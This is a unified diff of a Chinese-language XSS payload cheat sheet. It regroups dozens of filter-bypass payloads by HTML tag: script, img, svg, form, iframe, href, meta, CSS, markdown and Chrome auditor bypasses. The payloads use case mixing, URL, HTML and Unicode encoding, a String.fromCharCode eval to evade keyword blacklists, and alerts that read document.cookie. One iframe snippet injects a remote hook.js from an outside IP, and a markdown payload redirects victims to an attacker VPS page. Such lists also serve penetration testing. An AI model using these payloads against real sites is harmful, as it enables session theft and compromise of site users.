@@ -12,78 +12,108 @@ Payload
 
 常用的XSS绕过payload
 ---------------------------------------------------
-+ ``%26%2360;/u%26%2362;``
-+ ``<alert(1) onfocus="attributes[0].value=localName,new onfocus" autofocus tabindex=1>``
-+ ``<img src="x" onerror=alert(1)>``
-+ ``<img src="1" onerror=location="javascript:alert(1)">``
-+ ``<img src="1" onerror=location="javascript:alert%281%29">``
-+ ``<img src=1 onmouseover=alert('xss')>``
-+ ``<img src=1 onerror=alert(1)>``
-+ ``<iMg src=1 oNeRrOr=alert(1)>``
-+ ``<ImG src=1 OnErRoR=alert(1)>``
-+ ``<img src=1 onerror="alert(&quot;M&quot;)">``
-+ ``<svg onload=alert(1)>``
-+ ``onpointerrawupdate=(prompt)(123)%3E``   //这个事件只针对谷歌
-+ ``<a href="javascript:alert(1)">baidu</a>``
-+ ``<a href="javascript:aaa" onmouseover="alert(/xss/)">aa</a>``
-+ ``<script>alert('xss')</script>``
-+ ``<script>prompt('xss')</script>``
-+ ``<script>\u0061\u006c\u0065\u0072\u0074(1)</script>``
-+ ``<script>alert(1)</script>``
-+ ``<sCrIpT>alert(1)</sCrIpT>``
-+ ``<ScRiPt>alert(1)</ScRiPt>``
-+ ``<sCrIpT>alert(1)</ScRiPt>``
-+ ``<ScRiPt>alert(1)</sCrIpT>``
-+ ``%3Cscript%3Ealert(1)%3C/script%3E``
-+ ``%253Cscript%253Ealert(1)%253C/script%253E``
-+ ``&#x3C;script&#x3E;alert(1)&#x3C;/script&#x3E;``
-+ ``&#x253C;script&#x253E;alert(1)&#x253C;/script&#x3E;``
-+ ``\u003Cscript\u003Ealert(1)\u003C/script\u003E``
-+ ``<input value="" onclick=alert('xss') type="text">``
-+ ``<input name="name" value="" onmouseover=prompt('xss') bad="">``
-+ ``<iframe src="javascript:alert('xss')"><iframe>``
-+ ``<iframe src="data:text/html;base64,PHNjcmlwdD5hbGVydCgneHNzJyk8L3NjcmlwdD4=">``
-+ ``<iframe src="aaa" onmouseover=alert('xss') /><iframe>``
-+ ``<iframe src="javascript:prompt(`xss`)"></iframe>``
-+ ``<embed id=x onfocus=alert(document.cookie) type=text/html autofocus>``
-+ ``<object id=x onfocus=alert(1) type=text/html>``
++ base:
+    - ``%26%2360;/u%26%2362;``
++ alert:
+    - ``<alert(1) onfocus="attributes[0].value=localName,new onfocus" autofocus tabindex=1>``
++ script:
+    - ``<script>alert('xss')</script>``
+    - ``<script>prompt('xss')</script>``
+    - ``<script>\u0061\u006c\u0065\u0072\u0074(1)</script>``
+    - ``<script>alert(1)</script>``
+    - ``<sCrIpT>alert(1)</sCrIpT>``
+    - ``%3Cscript%3Ealert(1)%3C/script%3E``
+    - ``%253Cscript%253Ealert(1)%253C/script%253E``
+    - ``&#x3C;script&#x3E;alert(1)&#x3C;/script&#x3E;``
+    - ``&#x253C;script&#x253E;alert(1)&#x253C;/script&#x3E;``
+    - ``\u003Cscript\u003Ealert(1)\u003C/script\u003E``
++ img
+    - ``<img src="x" onerror=alert(1)>``
+    - ``<img src="1" onerror=location="javascript:alert(1)">``
+    - ``<img src="1" onerror=location="javascript:alert%281%29">``
+    - ``<img src=1 onmouseover=alert('xss')>``
+    - ``<iMg src=1 oNeRrOr=alert(1)>``
+    - ``<img src=1 onerror="alert(&quot;M&quot;)">``
+    - ``<img src=x onmouseover="{if(1){prompt(1)}}">``
+    - ``<img src=x on(mouseover)=if(event.target.tagName=='IMG')(prompt)(1)>``
+    - ``<img src=x onmouseover="&#x69;&#x66;&#x28;&#x31;&#x29;&#x7B;&#x70;&#x72;&#x6F;&#x6D;&#x70;&#x74;&#x28;&#x31;&#x29;&#x7D;">``
+    - ``<img src=x onmouseover="ｐｒｏｍｐｔ(1)">``
+    - ``<img src=x onmouseover="(function(){prompt(1)})();">``
+    - ``<img src=x onerror=javascript:new Function('document.body.style.background="red"')()>``
+    - 利用内联事件绑定绕过过滤。例如：
+        ::
+            
+            <img src=x>
+            <script>
+            document.querySelector('img').onmouseover = function() { prompt(1) }
+            </script>
++ svg
+    - ``<svg onload=alert(1)>``
+    - ``<svg/onload=alert(1)>``
+    - ``<svg><script>alert(1)</script></svg>``
+    - ``<svg><script>prompt('xss')</script></svg>``
++ input
+    - ``<input value="" onclick=alert('xss') type="text">``
+    - ``<input name="name" value="" onmouseover=prompt('xss') bad="">``
+    - ``<form action=javascript:alert(1)><input type=submit>``
+    - ``<form><button formaction=javascript:alert(1)>M``
+    - ``<form><input formaction=javascript:alert(1) type=submit value=M>``
+    - ``<form><input formaction=javascript:alert(1) type=image value=M>``
+    - ``<form><input formaction=javascript:alert(1) type=image src=1>``
+    - ``q=<form><input value=alert(1)></form><xss oncontentvisibilityautostatechange=Function(document.forms[0].elements[0].value)() popover id=x style=display:block;content-visibility:auto>XSS</xss>``
+    - ``q=<form><input value=alert?.(1)></form><xss oncontentvisibilityautostatechange=Function?.(document.forms[0].elements[0].value)() popover id=x style=display:block;content-visibility:auto>XSS</xss>````
++ iframe
+    - ``<iframe src="javascript:alert('xss')"><iframe>``
+    - ``<iframe src="aaa" onmouseover=alert('xss') /><iframe>``
+    - ``<iframe src="javascript:prompt(`xss`)"></iframe>``
+    - onload
+        ::
+
+            <iframe onload='
+                var sc   = document.createElement("scr" + "ipt");
+                sc.type  = "text/javascr" + "ipt";
+                sc.src   = "http://1.2.3.4/js/hook.js";
+                document.body.appendChild(sc);
+                '
+            />
+    - ``<iframe src="data:text/html;base64,PHNjcmlwdD5hbGVydCgneHNzJyk8L3NjcmlwdD4=">``
+    - ``<iframe src="data:text/html,<iframe src=javascript:alert('M')></iframe>"></iframe>``
+    - ``<iframe src=data:image/png;base64,PGltZyBzcmM9MSBvbmVycm9yPWFsZXJ0KDEpPg==></iframe>``
+    - ``<iframe srcdoc=<svg/o&#x6E;load&equals;alert&lpar;1)&gt;></iframe>``
+    - ``<iframe src=https://baidu.com width=1366 height=768></iframe>``
+    - ``<iframe src=javascript:alert(1) width=1366 height=768></iframe``
++ href
+    - ``<a href="javascript:alert(1)">baidu</a>``
+    - ``<a href="javascript:aaa" onmouseover="alert(/xss/)">aa</a>``
+    - ``<a href=javascript:/0/,alert(%22M%22)>M</a>``
+    - ``<a href=javascript:/00/,alert(%22M%22)>M</a>``
+    - ``<a href=javascript:/000/,alert(%22M%22)>M</a>``
+    - ``<a href=javascript:/M/,alert(%22M%22)>M</a>``
+    - ``<a href="data:text/html;base64,amF2YXNjcmlwdDphbGVydCgxKQo=">``
++ meta
+    - ``<meta http-equiv="refresh" content="0;url=javascript:alert(1)">``
+    - ``<meta http-equiv="refresh" content="0;url=data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTs8L3NjcmlwdD4=">``
+    - ``<META HTTP-EQUIV="Link" Content="<http://ha.ckers.org/xss.css>; REL=stylesheet">``
++ embed
+    - ``<embed id=x onfocus=alert(document.cookie) type=text/html autofocus>``
++ object
+    - ``<object id=x onfocus=alert(1) type=text/html>``
++ marquee
+    - ``<marquee onscroll=alert(1)>``
+    - ``<mArQuEe OnScRoLl=alert(1)>``
+    - ``<MaRqUeE oNsCrOlL=alert(1)>``
++ details
+    - ``<details/open/ontoggle=confirm('XSS')>``
 + ``eval(String.fromCharCode(97,108,101,114,116,40,100,111,99,117,109,101,110,116,46,99,111,111,107,105,101,41))``
     适用于绕过黑名单 alert 在跨站中，String.fromCharCode 主要是使到
     一些已经被列入黑名单的关键字或语句安全通过检测，把关键字或语句转换成为 ASCII 码，
     然后再用 String.fromCharCode 还原，因为大多数的过滤系统都不会把 String.fromCharCode
     加以过滤，例如关键字 alert 被过滤掉，那就可以这么利用 alert(document.cookie)
-+ ``<marquee onscroll=alert(1)>``
-+ ``<mArQuEe OnScRoLl=alert(1)>``
-+ ``<MaRqUeE oNsCrOlL=alert(1)>``
-+ ``<details/open/ontoggle=confirm('XSS')>``
-
-
-特殊的绕过
----------------------------------------------------
-+ ``<img src=x on(mouseover)=if(event.target.tagName=='IMG')(prompt)(1)>``
-+ 利用 JavaScript 语句块绕过过滤。例如： ``<img src=x onmouseover="{if(1){prompt(1)}}">``
-+ 利用 HTML 编码绕过过滤。例如： ``<img src=x onmouseover="&#x69;&#x66;&#x28;&#x31;&#x29;&#x7B;&#x70;&#x72;&#x6F;&#x6D;&#x70;&#x74;&#x28;&#x31;&#x29;&#x7D;">``
-+ 利用特殊字符绕过过滤。例如 ``<img src=x onmouseover="ｐｒｏｍｐｔ(1)">``
-+ 利用内联事件绑定绕过过滤。例如：
-    ::
-        
-        <img src=x>
-        <script>
-        document.querySelector('img').onmouseover = function() { prompt(1) }
-        </script>
-+ 用 JavaScript 闭包绕过过滤。例如： ``<img src=x onmouseover="(function(){prompt(1)})();">``
-
-伪协议
----------------------------------------------------
-- ``<a href=javascript:/0/,alert(%22M%22)>M</a>``
-- ``<a href=javascript:/00/,alert(%22M%22)>M</a>``
-- ``<a href=javascript:/000/,alert(%22M%22)>M</a>``
-- ``<a href=javascript:/M/,alert(%22M%22)>M</a>``
-
++ 谷歌事件
+    - ``onpointerrawupdate=(prompt)(123)%3E``   //这个事件只针对谷歌
 
 Chrome XSS auditor bypass
 ---------------------------------------------------
-
 - ``?param=https://&param=@z.exeye.io/import%20rel=import%3E``
 - ``<base href=javascript:/M/><a href=,alert(1)>M</a>``
 - ``<base href=javascript:/M/><iframe src=,alert(1)></iframe>``
@@ -131,14 +161,9 @@ svg图片上传
         </foreignObject>
     </svg>
 
-过期的payload
----------------------------------------------------
-- src=javascript:alert基本不可以用
-- css expression特性只在旧版本ie可用
 
 css
 ---------------------------------------------------
-
 ::
 
     <div style="background-image:url(javascript:alert(/xss/))">
@@ -147,7 +172,6 @@ css
 
 markdown
 ---------------------------------------------------
-
 ::
 
     [a](javascript:prompt(document.cookie))
@@ -164,41 +188,6 @@ markdown
 + markdown转html标签
     - 转化前： ``[ hax ](http://hax//onmouseover=location='https://yourvps.com/hack.html';"`hax`zzz)``
     - 转换后： ``<a href="&lt:a href=" http:="" hax="" onmouseover="location='https://yourvps.com/hack.html';&quot:&quot;" target="_blank" rel="noopener noreferrer">``
-
-iframe
----------------------------------------------------
-
-::
-
-    <iframe onload='
-        var sc   = document.createElement("scr" + "ipt");
-        sc.type  = "text/javascr" + "ipt";
-        sc.src   = "http://1.2.3.4/js/hook.js";
-        document.body.appendChild(sc);
-        '
-    />
-
-- ``<iframe src=javascript:alert(1)></iframe>``
-- ``<iframe src="data:text/html,<iframe src=javascript:alert('M')></iframe>"></iframe>``
-- ``<iframe src=data:text/html;base64,PGlmcmFtZSBzcmM9amF2YXNjcmlwdDphbGVydCgiTWFubml4Iik+PC9pZnJhbWU+></iframe>``
-- ``<iframe src=data:image/png;base64,PGltZyBzcmM9MSBvbmVycm9yPWFsZXJ0KDEpPg==></iframe>``
-- ``<iframe srcdoc=<svg/o&#x6E;load&equals;alert&lpar;1)&gt;></iframe>``
-- ``<iframe src=https://baidu.com width=1366 height=768></iframe>``
-- ``<iframe src=javascript:alert(1) width=1366 height=768></iframe``
-
-form
----------------------------------------------------
-
-- ``<form action=javascript:alert(1)><input type=submit>``
-- ``<form><button formaction=javascript:alert(1)>M``
-- ``<form><input formaction=javascript:alert(1) type=submit value=M>``
-- ``<form><input formaction=javascript:alert(1) type=image value=M>``
-- ``<form><input formaction=javascript:alert(1) type=image src=1>``
-
-meta
----------------------------------------------------
-
-``<META HTTP-EQUIV="Link" Content="<http://ha.ckers.org/xss.css>; REL=stylesheet">``
 
 CRLF
 ---------------------------------------------------
